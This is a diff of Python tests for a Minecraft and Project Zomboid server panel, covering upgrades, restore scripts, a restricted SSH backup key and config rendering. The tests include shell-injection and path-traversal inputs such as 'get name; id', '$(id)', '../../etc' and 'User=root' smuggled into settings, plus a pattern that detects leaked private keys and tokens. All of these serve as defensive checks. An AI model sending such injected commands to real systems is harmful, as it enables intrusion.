+        self.assertEqual((found["next"]["launcher"], found["next"]["mode"], found["build"]), ("paper-26.4-12.jar", "paper", None))
+        job = self.apply_now()
+        self.assertEqual(job["step"], "done", job)
+        self.assertIn("-Xmx5G -jar paper-26.4-12.jar nogui", self.command().stdout)
+        with open(f"{self.base}/jdk/bin/patched") as f:
+            self.assertIn("-Dpaperclip.patchonly=true -jar paper-26.4-12.jar", f.read())
+        self.assertTrue(os.path.exists(f"{self.base}/server/cache/mojang.jar"))  # what the test start fetched, so the real start doesn't
+        self.assertIsNone(self.extras()["build"])
+
+    def test_a_newer_minecraft_on_paper(self):
+        self.updates("check")
+        found = self.extras()
+        self.assertEqual((found["upgrade"], found["build"]), ("26.4.1", None))  # the newest one paper has a stable build for
+        self.assertEqual(self.prepare(version="26.4.1")["step"], "ready")
+        found = self.extras()
+        self.assertEqual((found["next"]["launcher"], found["next"]["unlisted"]), ("paper-26.4.1-12.jar", ["Essentials"]))
+        self.assertEqual(self.apply_now()["step"], "done")
+        self.assertIn("-jar paper-26.4.1-12.jar nogui", self.command().stdout)
+        self.assertEqual(self.prepare(version="26.4")["step"], "failed")  # no going back
+
+    def test_a_paper_server_stays_one(self):
+        for mode in ("modded", "datapacks", "plain"):
+            job = self.prepare(mode=mode)
+            self.assertEqual(job["step"], "failed")
+            self.assertIn("a paper server stays a paper server", job["error"])
+        self.assertIsNone(self.extras()["next"])
+
+    def test_a_plugin_that_does_not_load_is_named(self):
+        self.send("plugins", "broken.jar", plugin("Broken"))
+        job = self.apply_now()
+        self.assertEqual(job["step"], "failed")
+        self.assertIn("broken.jar: it didn't load: Unknown/missing dependency plugins: [Vault]", job["error"])
+        test = self.extras()["test"]
+        self.assertEqual((test["up"], list(test["plugins"])), (True, ["broken.jar"]))
+        self.assertFalse(self.ran("restart minecraft.service"))
+        self.assertEqual(self.do("allow")[0], 200)
+        self.assertEqual(self.apply_now()["step"], "done")
+        self.assertIn("broken.jar", self.plugins())
+
+    def test_papers_log_reads_like_minecrafts(self):
+        server = {"id": "minecraft"}
+        line = panel.read_line(json.dumps({"MESSAGE": "[12:00:01 INFO]: <classy117> hello", "_SYSTEMD_UNIT": "minecraft.service"}), server)
+        self.assertEqual((line["level"], line["chat"]["who"], line["chat"]["text"]), ("INFO", "classy117", "hello"))
+        line = panel.read_line(json.dumps({"MESSAGE": "[12:00:01 WARN]: Can't keep up!", "_SYSTEMD_UNIT": "minecraft.service"}), server)
+        self.assertEqual(line["level"], "WARN")
+        self.assertRegex("[12:00:01 WARN]: Can't keep up! Is the server overloaded?", panel.games.KINDS["minecraft"].lag_line)
+
+
+for _name in [n for n in dir(UpgradeTest) if n.startswith("test_") and n not in vars(PaperTest)]:
+    setattr(PaperTest, _name, None)  # those are for a Fabric server
+
+
+class DoormanTest(unittest.TestCase):
+    """The stand-in that answers on Minecraft's port while Minecraft is off."""
+
+    def setUp(self):
+        tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(tmp.cleanup)
+        self.file, self.port = os.path.join(tmp.name, "notice"), free_port()
+        with open(self.file, "w") as f:
+            f.write("oakcraft is restarting.\n")
+        self.process = subprocess.Popen([sys.executable, "-I", f"{ROOT}/app/doorman.py"], stdout=subprocess.PIPE, text=True,
+                                        env={"DOORMAN_PORT": str(self.port), "NOTICE_FILE": self.file})
+        self.addCleanup(self.process.communicate)
+        self.addCleanup(self.process.terminate)
+        self.process.stdout.readline()
+
+    def join(self, wants):
+        conn = socket.create_connection(("127.0.0.1", self.port), timeout=5)
+        self.addCleanup(conn.close)
+        hello = b"\0" + panel.varint(779) + panel.varint(9) + b"localhost" + struct.pack(">H", 25565) + panel.varint(wants)
+        conn.sendall(panel.varint(len(hello)) + hello)
+        return conn
+
+    def test_server_list(self):
+        conn = self.join(1)
+        conn.sendall(b"\1\0")
+        reply = io.BytesIO(doorman.packet(conn))
+        self.assertEqual(reply.read(1), b"\0")
+        self.assertEqual(json.loads(reply.read()[doorman_skip(reply.getvalue()):])["description"]["text"], "oakcraft is restarting.")
+        conn.sendall(b"\x09\1" + b"12345678")
+        self.assertEqual(doorman.packet(conn), b"\1" + b"12345678")
+
+    def test_joining(self):
+        os.utime(self.file, (1, 1))  # an old reason isn't used
+        conn = self.join(2)
+        conn.sendall(b"\5\0abcd")
+        self.assertIn(b"offline right now", doorman.packet(conn))
+
+    def test_rubbish_does_not_stop_it(self):
+        for rubbish in (b"\xfe\1", b"\xff" * 50, b"GET / HTTP/1.1\r\n\r\n", b"\2\0\xff", b"", b"\1\0"):
+            with socket.create_connection(("127.0.0.1", self.port), timeout=5) as conn:
+                conn.sendall(rubbish)
+        self.test_server_list()
+
+
+def doorman_skip(body):
+    """How many bytes the text's length takes, after the packet id."""
+    return 1 if body[1] < 0x80 else 2
+
+
+class RestoreTest(unittest.TestCase):
+    """Runs the real restore script on a made-up world in a temporary folder."""
+
+    def setUp(self):
+        tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(tmp.cleanup)
+        self.base = os.path.join(tmp.name, "mc")
+        self.bin = os.path.join(tmp.name, "bin")
+        os.makedirs(self.base + "/server")
+        os.makedirs(self.base + "/backups")
+        os.mkdir(self.bin)
+        open(self.base + "/backups/.lock", "w").close()
+        self.tool("runuser", 'shift 3; exec "$@"')
+        self.tool("install", 'mkdir -p "${@: -1}"')
+        self.tool("systemctl", f'S={self.base}/running; echo "$*" >> {self.base}/calls\n'
+                               'case "$1" in is-active) [ -e $S ];; stop) rm -f $S;; start) touch $S;; esac')
+        self.world("old")
+        os.makedirs(self.base + "/server/world/region")
+        with gzip.open(self.base + "/server/world/level.dat", "wb") as f:
+            f.write(b"level")
+        with open(self.base + "/server/world/region/r.0.0.mca", "w") as f:
+            f.write("x")
+        sh = ("cd %s && tar -czf backups/server-2026-01-01-00-00.tar.gz server && cd backups && "
+              "sha256sum server-2026-01-01-00-00.tar.gz > server-2026-01-01-00-00.tar.gz.sha256")
+        subprocess.run(["bash", "-c", sh % self.base], check=True)
+        self.world("new")
+        open(self.base + "/running", "w").close()
+
+    def tool(self, name, text):
+        path = os.path.join(self.bin, name)
+        with open(path, "w") as f:
+            f.write("#!/bin/bash\n" + text + "\n")
+        os.chmod(path, 0o755)
+
+    def world(self, text=None, folder="server"):
+        path = f"{self.base}/{folder}/server.properties"
+        if text is None:
+            with open(path) as f:
+                return f.read()
+        with open(path, "w") as f:
+            f.write(text)
+
+    def restore(self, ident="2026-01-01-00-00"):
+        return subprocess.run(["bash", os.path.join(ROOT, "deploy/mc-restore.sh"), ident], text=True,
+                              capture_output=True, env={"PATH": self.bin + ":/usr/bin:/bin", "MC_BASE": self.base, "NOTICE_FILE": os.environ.get("NOTICE_FILE", "/none")})
+
+    def aside(self):
+        return [n for n in os.listdir(self.base) if n.startswith("server-before-restore-")]
+
+    def unchanged(self, result):
+        self.assertNotEqual(result.returncode, 0, result.stdout)
+        self.assertEqual(self.world(), "new")
+        self.assertEqual(self.aside(), [])
+        self.assertTrue(os.path.exists(self.base + "/running"))
+        self.assertFalse([n for n in os.listdir(self.base) if n.startswith(".restore")])
+
+    def test_restore_keeps_the_current_world(self):
+        result = self.restore()
+        self.assertEqual(result.returncode, 0, result.stdout + result.stderr)
+        self.assertEqual(self.world(), "old")
+        self.assertEqual(self.world(folder=self.aside()[0]), "new")
+        self.assertTrue(os.path.exists(self.base + "/running"))
+        self.assertFalse([n for n in os.listdir(self.base) if n.startswith(".restore")])
+
+    def test_check_changes_nothing(self):
+        def check(which="2026-01-01-00-00"):
+            return subprocess.run(["bash", os.path.join(ROOT, "deploy/mc-restore.sh"), "--check", which],
+                                  text=True, capture_output=True,
+                                  env={"PATH": self.bin + ":/usr/bin:/bin", "MC_BASE": self.base})
+        result = check()
+        self.assertEqual(result.returncode, 0, result.stdout + result.stderr)
+        self.assertIn("Nothing was changed", result.stdout)
+        self.assertEqual((self.world(), self.aside()), ("new", []))
+        self.assertFalse(os.path.exists(self.base + "/calls"))  # systemctl was never used
+        self.assertFalse([n for n in os.listdir(self.base) if n.startswith(".restore")])
+        with open(self.base + "/backups/server-2026-01-01-00-00.tar.gz", "ab") as f:
+            f.write(b"x")
+        self.unchanged(check())
+        self.assertIn("ERROR: server-2026-01-01-00-00.tar.gz didn't pass its test", check("newest").stdout)
+
+    def test_monthly_check(self):
+        def check(name, change):
+            """A newer backup with something wrong in it, or nothing."""
+            subprocess.run(["bash", "-c", f"cd {self.base} && {change} && tar -czf backups/{name} server && cd backups && sha256sum {name} > {name}.sha256"], check=True)
+            return subprocess.run(["bash", os.path.join(ROOT, "deploy/mc-restore.sh"), "--check", "newest"], text=True, capture_output=True,
+                                  env={"PATH": self.bin + ":/usr/bin:/bin", "MC_BASE": self.base})
+        good = check("server-2026-01-02-00-00.tar.gz", "true")
+        self.assertIn("OK: server-2026-01-02-00-00.tar.gz is intact", good.stdout, good.stderr)
+        for day, change, said in (("03", "rm server/world/region/*", "is empty"), ("04", "echo x > server/world/level.dat", "damaged")):
+            bad = check(f"server-2026-01-{day}-00-00.tar.gz", change)
+            self.assertNotEqual(bad.returncode, 0)
+            self.assertIn(said, bad.stdout)
+            self.assertTrue(bad.stdout.splitlines()[-1].startswith(f"ERROR: server-2026-01-{day}"), bad.stdout)
+        self.assertFalse([n for n in os.listdir(self.base) if n.startswith(".restore")])
+        self.assertTrue(os.path.exists(self.base + "/running"))
+
+    def test_save_before_stop(self):
+        os.makedirs(self.base + "/tools/mcrcon")
+        with open(self.base + "/tools/rcon.pass", "w") as f:
+            f.write("pw")
+        tool = self.base + "/tools/mcrcon/mcrcon"
+
+        def save(code, pid="1"):
+            with open(tool, "w") as f:
+                f.write(f'#!/bin/bash\necho "$MCRCON_PASS $*" >> {self.base}/saves\nexit {code}\n')
+            os.chmod(tool, 0o755)
+            return subprocess.run(["bash", os.path.join(ROOT, "deploy/mc-save.sh")], text=True, capture_output=True,
+                                  env={"PATH": self.bin + ":/usr/bin:/bin", "MC_BASE": self.base, "MAINPID": pid, "NOTICE_FILE": self.base + "/notice"})
+        self.assertIn("World saved", save(0).stdout)
+        self.assertIn("ERROR", save(1).stdout)
+        self.assertEqual(save(0, "").stdout, "")  # already exited
+        with open(self.base + "/saves") as f:
+            self.assertEqual(f.read(), "pw list\npw kick @a The server is closing. Try again in a few minutes.\npw save-all flush\n" * 2)
+        with open(self.base + "/notice", "w") as f:
+            f.write("oakcraft is restarting.\n")
+        save(0)
+        with open(self.base + "/saves") as f:
+            self.assertIn("pw kick @a oakcraft is restarting.\npw save", f.read())
+
+    def test_everyone_is_warned(self):
+        os.makedirs(self.base + "/tools/mcrcon")
+        with open(self.base + "/tools/rcon.pass", "w") as f:
+            f.write("pw")
+        tool = self.base + "/tools/mcrcon/mcrcon"
+        with open(tool, "w") as f:
+            f.write(f'#!/bin/bash\necho "$*" >> {self.base}/saves\n[ "$1" = list ] && echo "There are $(cat {self.base}/online) of a max of 20 players online: x"\nexit 0\n')
+        os.chmod(tool, 0o755)
+        self.tool("sleep", f'echo "sleep $1" >> {self.base}/saves')
+        self.tool("logger", f'echo "$*" >> {self.base}/logged')
+        notice = self.base + "/notice"
+
+        def stop(online, why=None, jobs=""):
+            for path, text in ((self.base + "/online", online), (self.base + "/saves", ""), (notice, why)):
+                if text is None:
+                    if os.path.exists(path):
+                        os.remove(path)
+                else:
+                    with open(path, "w") as f:
+                        f.write(text)
+            self.tool("systemctl", f'[ "$1" = list-jobs ] && echo "{jobs}"')
+            subprocess.run(["bash", os.path.join(ROOT, "deploy/mc-save.sh")], check=True, capture_output=True,
+                           env={"PATH": self.bin + ":/usr/bin:/bin", "MC_BASE": self.base, "MAINPID": "1", "NOTICE_FILE": notice})
+            with open(self.base + "/saves") as f:
+                lines = [line for line in f.read().splitlines() if line != "list"]
+            return ["".join(part["text"] for part in json.loads(line[12:])) if line.startswith("tellraw @a ") else line for line in
+                    (line.replace("tellraw @a ", "tellraw @a  ", 1) for line in lines)]
+        self.assertEqual(stop("2"), ["[Server] The server closes in 30 seconds. The world is saved first.", "sleep 20",
+                                     "[Server] The server closes in 10 seconds.", "sleep 5", "[Server] The server closes in 5 seconds.", "sleep 5",
+                                     "kick @a The server is closing. Try again in a few minutes.", "save-all flush"])
+        with open(self.base + "/logged") as f:
+            self.assertEqual(f.readline(), "-t mc-tell -- [Server] The server closes in 30 seconds. The world is saved first.\n")
+        self.assertEqual(len(stop("0")), 2)  # nobody to warn
+        self.assertIn("goes back to an earlier backup in 30 seconds. What you do from now on won't be kept.", stop("1", "oakcraft is going back to an earlier backup. Try")[0])
+        lines = stop("1", "oakcraft is restarting.", "12 reboot.target start waiting")
+        self.assertIn("The computer it runs on is restarting, and", lines[0])
+        self.assertIn("kick @a The computer the server runs on is restarting. Try", lines[-2])
+        lines = stop("1", None, "7 minecraft.service restart running")
+        self.assertEqual((lines[0], lines[-2]), ("[Server] The server restarts in 30 seconds. The world is saved first.", "kick @a The server is restarting. Try again in a minute."))
+        self.assertIn('is restarting. Reason: a \'new\' mod.', stop("1", 'oakcraft is restarting. Reason: a "new" mod.')[0])
+        self.tool("ps", "echo 5")  # the server only runs since 5 seconds, so a reason from a minute ago was about the last stop
+        self.tool("stat", "echo $(($(date +%s) - 60))")
+        self.assertIn("The server is closing.", stop("0", "oakcraft is restarting.")[0])
+        self.tool("stat", "date +%s")
+        self.assertIn("kick @a oakcraft is restarting.", stop("0", "oakcraft is restarting.")[0])
+        with open(self.base + "/warned", "w"):
+            pass
+        self.assertEqual(len(stop("1")), 2)  # the panel did it
+
+    def test_failed_restore_tells_players(self):
+        os.makedirs(self.base + "/tools/mcrcon")
+        with open(self.base + "/tools/rcon.pass", "w") as f:
+            f.write("pw")
+        with open(self.base + "/tools/mcrcon/mcrcon", "w") as f:
+            f.write(f'#!/bin/bash\necho "$*" >> {self.base}/saves\necho "There are 1 of a max of 20 players online: x"\n')
+        os.chmod(self.base + "/tools/mcrcon/mcrcon", 0o755)
+        self.tool("logger", "")
+        with open(self.base + "/notice", "w") as f:
+            f.write("oakcraft is going back to an earlier backup. Try again in a few minutes.")
+        os.environ["NOTICE_FILE"] = self.base + "/notice"
+        self.addCleanup(os.environ.pop, "NOTICE_FILE")
+        self.assertEqual(self.restore().returncode, 0)
+        self.assertFalse(os.path.exists(self.base + "/saves"))
+        self.unchanged_after_damage()
+
+    def unchanged_after_damage(self):
+        with open(self.base + "/backups/server-2026-01-01-00-00.tar.gz", "ab") as f:
+            f.write(b"x")
+        self.assertNotEqual(self.restore().returncode, 0)
+        with open(self.base + "/saves") as f:
+            self.assertIn("Never mind, the server stays as it is.", f.read())
+
+    def test_stopped_server_stays_stopped(self):
+        os.remove(self.base + "/running")
+        self.assertEqual(self.restore().returncode, 0)
+        self.assertFalse(os.path.exists(self.base + "/running"))
+
+    def test_damaged_backup_never_stops_the_server(self):
+        with open(self.base + "/backups/server-2026-01-01-00-00.tar.gz", "r+b") as f:
+            f.seek(30)
+            f.write(b"\xff\xff")
+        self.unchanged(self.restore())
+        if os.path.exists(self.base + "/calls"):
+            with open(self.base + "/calls") as f:
+                self.assertNotIn("stop", f.read())
+
+    def test_failed_swap_is_undone(self):
+        self.tool("mv", 'case "$*" in *.restore-*/server\\ */mc/server) exit 1;; esac; exec /usr/bin/mv "$@"')
+        self.unchanged(self.restore())
+
+    def test_lock_and_names(self):
+        lock = subprocess.Popen(["flock", self.base + "/backups/.lock", "sh", "-c", "echo locked; read x"],
+                                stdin=subprocess.PIPE, stdout=subprocess.PIPE, text=True)
+        self.assertEqual(lock.stdout.readline(), "locked\n")
+        self.unchanged(self.restore())
+        lock.communicate("\n")
+        self.unchanged(self.restore("../../etc"))
+        self.unchanged(self.restore("2025-01-01-00-00"))
+
+    def test_backup_list(self):
+        open(self.base + "/backups/server-2026-02-02-00-00.tar.gz", "w").close()  # no checksum: not checked yet
+        out = subprocess.run(["bash", os.path.join(ROOT, "deploy/list-backups.sh"), self.base + "/backups"],
+                             capture_output=True, text=True).stdout
+        self.assertRegex(out, r"^server-2026-01-01-00-00\.tar\.gz \d+\n$")
+
+    def test_delete_takes_one_backup_and_never_the_last(self):
+        def delete(ident):
+            return subprocess.run(["bash", os.path.join(ROOT, "deploy/mc-delete.sh"), ident], text=True, capture_output=True,
+                                  env={"PATH": "/usr/bin:/bin", "MC_BASE": self.base})
+        def names(folder):
+            return sorted(n for n in os.listdir(f"{self.base}/{folder}") if n.startswith("server-"))
+        first = "server-2026-01-01-00-00.tar.gz"
+        os.makedirs(self.base + "/kept-backups", exist_ok=True)
+        self.assertIn("only backup left", delete("2026-01-01-00-00").stdout)
+        for folder, ident in (("backups", "2026-01-02-00-00"), ("backups", "2026-01-03-00-00"), ("kept-backups", "2026-01-03-00-00")):
+            for end in ("", ".sha256"):
+                shutil.copy(f"{self.base}/backups/{first}{end}", f"{self.base}/{folder}/server-{ident}.tar.gz{end}")
+        with open(self.base + "/backups/server-2026-01-04-00-00.tar.gz", "w") as f:
+            f.write("never checked")
+        everything = names("backups"), names("kept-backups")
+        for wrong in ("", "../server", "2026-01-09-00-00", "2026-01-04-00-00", "2026-01-0?-00-00"):
+            self.assertNotEqual(delete(wrong).returncode, 0, wrong)
+        with open(self.base + "/backups/.lock") as lock:
+            fcntl.flock(lock, fcntl.LOCK_EX)
+            self.assertIn("is running", delete("2026-01-03-00-00").stdout)
+        self.assertEqual((names("backups"), names("kept-backups")), everything)
+        self.assertEqual(delete("2026-01-03-00-00").returncode, 0)
+        self.assertEqual(names("kept-backups"), [])
+        self.assertEqual(names("backups"), [n for n in everything[0] if "01-03" not in n])
+        self.assertEqual(delete("2026-01-01-00-00").returncode, 0)
+        self.assertNotEqual(delete("2026-01-02-00-00").returncode, 0)  # now it's the last one
+        self.assertEqual(self.world(), "new")
+
+    def test_a_kept_backup_can_be_restored(self):
+        os.rename(self.base + "/backups", self.base + "/kept-backups")
+        os.mkdir(self.base + "/backups")
+        open(self.base + "/backups/.lock", "w").close()
+        out = subprocess.run(["bash", os.path.join(ROOT, "deploy/list-backups.sh"), self.base + "/backups", self.base + "/kept-backups"],
+                             capture_output=True, text=True).stdout
+        self.assertRegex(out, r"^kept/server-2026-01-01-00-00\.tar\.gz \d+\n$")
+        self.assertEqual(self.restore().returncode, 0)
+        self.assertEqual(self.world(), "old")
+
+    @unittest.skipUnless(os.path.exists("/usr/sbin/sshd"), "needs sshd")
+    def test_deskpc_key_can_only_fetch_backups(self):
+        """A real SSH server on a spare port, with the same rules copies.sh installs."""
+        d = os.path.dirname(self.base)
+        for name in ("host", "deskpc"):
+            subprocess.run(["ssh-keygen", "-q", "-t", "ed25519", "-N", "", "-f", f"{d}/{name}"], check=True)
+        with open(f"{d}/deskpc.pub") as f, open(f"{d}/keys", "w") as out:
+            out.write("restrict " + " ".join(f.read().split()[:2]) + " deskpc\n")
+        self.tool("logger", f'echo "$*" >> {self.base}/logged')
+        self.tool("wrapper", f'export MC_BASE={self.base} PATH={self.bin}:/usr/bin:/bin COPIES_KEYS={d}/keys\n'
+                             f'exec bash {ROOT}/deploy/send-backup.sh')
+        with open(os.path.join(ROOT, "deploy/copies.sh")) as f:
+            rules = re.search(r"<<CONF\n(.*?)CONF\n", f.read(), re.S)[1]
+        user, port = subprocess.run(["id", "-un"], capture_output=True, text=True).stdout.strip(), free_port()
+        rules = (rules.replace("$MC_USER", user).replace("$keys", f"{d}/keys")
+                 .replace("/opt/classypanel/send-backup.sh", f"{self.bin}/wrapper"))
+        with open(f"{d}/sshd", "w") as f:
+            f.write(f"Port {port}\nListenAddress 127.0.0.1\nHostKey {d}/host\nPidFile none\nStrictModes no\n{rules}")
+        server = subprocess.Popen(["/usr/sbin/sshd", "-D", "-e", "-f", f"{d}/sshd"], stderr=subprocess.PIPE, text=True)
+        self.addCleanup(server.communicate)
+        self.addCleanup(server.terminate)
+        self.assertIn("listening", server.stderr.readline())
+
+        def ssh(*command, options=()):
+            return subprocess.run(["ssh", "-n", "-F", "none", "-i", f"{d}/deskpc", "-p", str(port), "-o", "BatchMode=yes",
+                                   "-o", "IdentitiesOnly=yes", "-o", "StrictHostKeyChecking=no", "-o",
+                                   "UserKnownHostsFile=/dev/null", "-o", "LogLevel=ERROR", *options,
+                                   f"{user}@127.0.0.1", *command], capture_output=True, timeout=20)
+        name = "server-2026-01-01-00-00.tar.gz"
+        open(self.base + "/backups/server-2026-02-02-00-00.tar.gz", "w").close()  # not checked, so not offered
+        with open(f"{self.base}/backups/{name}", "rb") as f:
+            original = f.read()
+        result = ssh("newest")
+        self.assertEqual(result.stdout.decode().split(),
+                         [name, str(len(original)), hashlib.sha256(original).hexdigest()], result.stderr)
+        self.assertEqual(ssh("get " + name).stdout, original)
+        self.assertEqual(ssh(f"done {name} 3").returncode, 0)
+        self.assertEqual(ssh("failed").returncode, 0)
+        with open(self.base + "/logged") as f:
+            self.assertEqual([line.split(" a verified")[0].split(" could")[0] for line in f], ["-t mc-offsite OK: deskpc has", "-t mc-offsite ERROR: deskpc"])
+        for bad in ("", "id", "get ../server/server.properties", "get server-2026-02-02-00-00.tar.gz",
+                    f"get {name}; id", f"done {name} $(id)", "newest; id"):
+            result = ssh(*([bad] if bad else []))
+            self.assertNotEqual(result.returncode, 0, bad)
+            self.assertEqual(result.stdout, b"", bad)
+
+
+class ZomboidTest(unittest.TestCase):
+    """A Project Zomboid server, through games.py: its player count, its console and messages to players."""
+    more_env = {}
+
+    def settings(self, config):
+        zomboid = config["servers"][0]
+        zomboid.update(id="zomboid", tab="zomboid", name="knoxtown", players="zomboid", max_players=16, log_tags=[], hide_lines=None)
+        for key in ("files_socket", "updates_socket", "test_unit", "copy_tag", "copy_to"):  # copies to another computer are Minecraft's only
+            zomboid.pop(key, None)
+        del config["servers"][1:]
+
+
+for _name in ("setUp", "launch", "stop", "put", "calls", "ask", "sign_in"):
+    setattr(ZomboidTest, _name, getattr(PanelTest, _name))
+
+
+def _zomboid_tests():
+    def test_players_come_from_its_console(self):
+        self.sign_in()
+        self.game.online = 2
+        state = self.ask("/api/state?server=zomboid")[1]
+        self.assertEqual((state["status"], state["players"]["online"], state["players"]["max"], state["players"]["names"]),
+                         ("online", 2, 16, ["classy117", "classy117"]))
+        self.assertIn("players", self.game.commands)
+
+    def test_it_only_offers_what_it_can_do(self):
+        self.sign_in()
+        can = self.ask("/api/about")[1]["servers"][0]["can"]
+        self.assertEqual(set(can), {"power", "count", "console", "backups", "restore"})
+        self.assertEqual(self.ask("/api/zomboid/player", {"do": "op", "name": "classy117"})[0], 404)
+
+    def test_quit_goes_through_the_button(self):
+        self.sign_in()
+        status, reply = self.ask("/api/zomboid/command", {"command": "quit"})
+        self.assertEqual(status, 409)
+        self.assertIn("stop button", reply["error"])
+        self.assertNotIn("quit", self.game.commands)
+        self.assertEqual(self.ask("/api/zomboid/command", {"command": "stop"})[0], 200)  # not a zomboid command, so it goes through
+
+    def test_messages_go_across_the_screen(self):
+        import games
+        self.assertEqual(games.of({"players": "zomboid"}).tell_command('the "server" restarts'), "servermsg \"the 'server' restarts\"")
+        self.assertIsNone(games.of({"players": "zomboid"}).tell_command("hi", "classy117"))
+        self.assertIsNone(games.of({"players": "unknown"}).tell_command("hi"))
+    return locals()
+
+
+for _name, _test in _zomboid_tests().items():
+    setattr(ZomboidTest, _name, _test)
+
+
+class NamesTest(unittest.TestCase):
+    """Nothing here says whose computer it was made on: names live in each computer's own servers.json."""
+
+    FINE = re.compile(r"10\.0\.0\.[09]\b|192\.168\.0\.0\b|192\.168\.1\.20\b|noreply@|@[\w.-]+\.(?:service|invalid|example)\b|@example\.|tail1234\.ts\.net|/home/you\b")
+    PRIVATE = re.compile(r"\b(?:192\.168|10\.\d+)\.\d+\.\d+\b|[\w.+-]+@[a-zA-Z][\w-]*\.[a-z]{2,}\b|\btail[0-9a-f]{4,}\.ts\.net|/home/[a-z]\w*|C:\\Users\\\w+"
+                         r"|claude\.ai/|-----BEGIN [A-Z ]*PRIVATE KEY|\bgh[pousr]_\w{20}|\btskey-")
+
+    def test_nothing_private(self):
+        checked = 0
+        for folder, folders, names in os.walk(ROOT):
+            folders[:] = [f for f in folders if f not in (".git", "__pycache__") and os.path.join(folder, f) != f"{ROOT}/tests/lists"]
+            for name in names:
+                path = os.path.join(folder, name)
+                with open(path, "rb") as f:
+                    data = f.read()
+                if b"\0" in data:
+                    continue
+                checked += 1
+                found = self.PRIVATE.findall(self.FINE.sub("", data.decode("utf-8")))
+                self.assertEqual(found, [], os.path.relpath(path, ROOT))
+        self.assertGreater(checked, 80)
+
+
+class RenderTest(unittest.TestCase):
+    """deploy/render.py fills this computer's settings into the units, and nothing about one computer is left in them."""
+
+    def render(self, change=None):
+        with open(f"{ROOT}/deploy/servers.json") as f:
+            config = json.load(f)
+        if change:
+            change(config)
+        d = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, d)
+        with open(f"{d}/servers.json", "w") as f:
+            json.dump(config, f)
+        run = lambda *args: subprocess.run([sys.executable, "-I", f"{ROOT}/deploy/render.py", *args], capture_output=True, text=True)
+        return run(f"{d}/servers.json", f"{ROOT}/deploy/servers.json", f"{d}/out"), run("--env", f"{d}/servers.json", f"{ROOT}/deploy/servers.json"), d
+
+    def test_the_files_name_no_computer(self):
+        for name in os.listdir(f"{ROOT}/deploy"):
+            if name.endswith((".service", ".socket", ".timer", ".path", ".conf", ".rules")):
+                with open(f"{ROOT}/deploy/{name}") as f:
+                    text = f.read()
+                self.assertNotIn("/opt/minecraft", text, name)
+                self.assertNotRegex(text, r"User=minecraft|\b(25565|25575|8090)\b|homebase|deskpc", name)
+
+    def test_another_computer(self):
+        def change(config):
+            config["port"] = 9000
+            config["servers"][0].update(base="/srv/mc", user="mc", unit="mc.service", game_port=25600, rcon_port=25601)
+        files, env, d = self.render(change)
+        self.assertEqual(files.returncode, 0, files.stderr)
+        everything = ""
+        for name in os.listdir(f"{d}/out"):
+            with open(f"{d}/out/{name}") as f:
+                everything += f.read()
+        self.assertNotRegex(everything, r"@[A-Z_]+@|/opt/minecraft|User=minecraft\b")
+        self.assertIn("ReadWritePaths=/srv/mc\n", everything)
+        self.assertIn('unit == "mc.service"', everything)
+        self.assertIn("Environment=DOORMAN_PORT=25600", everything)
+        self.assertIn("MC_RCON_PORT=25601", everything)
+        self.assertIn("MC_BASE=/srv/mc\nMC_USER=mc\nMC_UNIT=mc.service\nMC_GAME_PORT=25600\nMC_RCON_PORT=25601\nPANEL_PORT=9000\n", env.stdout)
+
+    def test_a_setting_missing_from_an_old_servers_json_comes_from_the_new_one(self):
+        def change(config):
+            del config["servers"][0]["base"], config["servers"][0]["user"]
+        files, env, d = self.render(change)
+        self.assertIn("MC_BASE=/opt/minecraft\nMC_USER=minecraft\n", env.stdout)
+
+    def test_a_setting_that_could_break_a_unit_is_refused(self):
+        for key, value in (("base", "/srv/mc\nUser=root"), ("base", "/srv/../etc"), ("user", "root; rm"), ("unit", "mc"),
+                           ("rcon_port", 70000), ("game_port", "1 2")):
+            files, env, d = self.render(lambda config: config["servers"][0].update({key: value}))
+            self.assertNotEqual(files.returncode, 0, (key, value))
+            self.assertNotEqual(env.returncode, 0, (key, value))
+            self.assertFalse(os.path.exists(f"{d}/out"), (key, value))
+
+
+class NewServerTest(unittest.TestCase):
+    """new_server.py, which new-minecraft.sh runs to build a Minecraft server from nothing, with a made-up Mojang and Fabric."""
+
+    def setUp(self):
+        test = self
+        self.jar, self.launcher, self.sha1 = b"mojang's server", b"fabric's launcher", None
+        self.paper, self.sha256 = b"paper", None
+        self.fabric = True
+
+        class Web(http.server.BaseHTTPRequestHandler):
+            def log_message(self, *args):
+                pass
+
+            def answer(self, data):
+                data = data if isinstance(data, bytes) else json.dumps(data).encode()
+                self.send_response(200)
+                self.send_header("Content-Length", str(len(data)))
+                self.end_headers()
+                self.wfile.write(data)
+
+            def do_GET(self):
+                base = test.web
+                if self.path == "/mc/game/version_manifest_v2.json":
+                    return self.answer({"latest": {"release": "26.4"}, "versions": [{"id": "26.4", "url": f"{base}/v/26.4.json"}]})
+                if self.path == "/v/26.4.json":
+                    return self.answer({"javaVersion": {"majorVersion": 25}, "downloads": {"server": {
+                        "url": f"{base}/server.jar", "size": len(test.jar), "sha1": test.sha1 or hashlib.sha1(test.jar).hexdigest()}}})
+                if self.path == "/server.jar":
+                    return self.answer(test.jar)
+                if self.path == "/v2/versions/loader/26.4":
+                    return self.answer([{"loader": {"version": "0.20.1", "stable": True}}] if test.fabric else [])
+                if self.path == "/v2/versions/installer":
+                    return self.answer([{"version": "2.0.1", "stable": False}, {"version": "1.1.2", "stable": True}])
+                if self.path == "/v2/versions/loader/26.4/0.20.1/1.1.2/server/jar":
+                    return self.answer(test.launcher)
+                if self.path == "/v3/projects/paper":
+                    return self.answer({"versions": {"26.4": ["26.4.1", "26.4"], "26.3": ["26.3", "26.3-rc-3"]}})
+                if self.path.endswith("/builds"):
+                    game = self.path.split("/")[5]
+                    builds = [] if game == "26.4.1" else [{"id": 7, "channel": "STABLE", "downloads": {"server:default": {
+                        "name": f"paper-{game}-7.jar", "size": len(test.paper), "url": f"{base}/paper/{game}.jar",
+                        "checksums": {"sha256": test.sha256 or hashlib.sha256(test.paper).hexdigest()}}}}]
+                    return self.answer(builds)
+                if self.path.startswith("/v3/projects/paper/versions/"):
+                    return self.answer({"version": {"java": {"version": {"minimum": 21}}}})
+                if self.path.startswith("/paper/"):
+                    return self.answer(test.paper)
+                self.send_error(404)
+        web = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Web)
+        self.addCleanup(web.server_close)
+        self.addCleanup(web.shutdown)
+        threading.Thread(target=web.serve_forever, args=(0.05,), daemon=True).start()
+        self.web = f"http://127.0.0.1:{web.server_port}"
+        self.base = tempfile.mkdtemp()
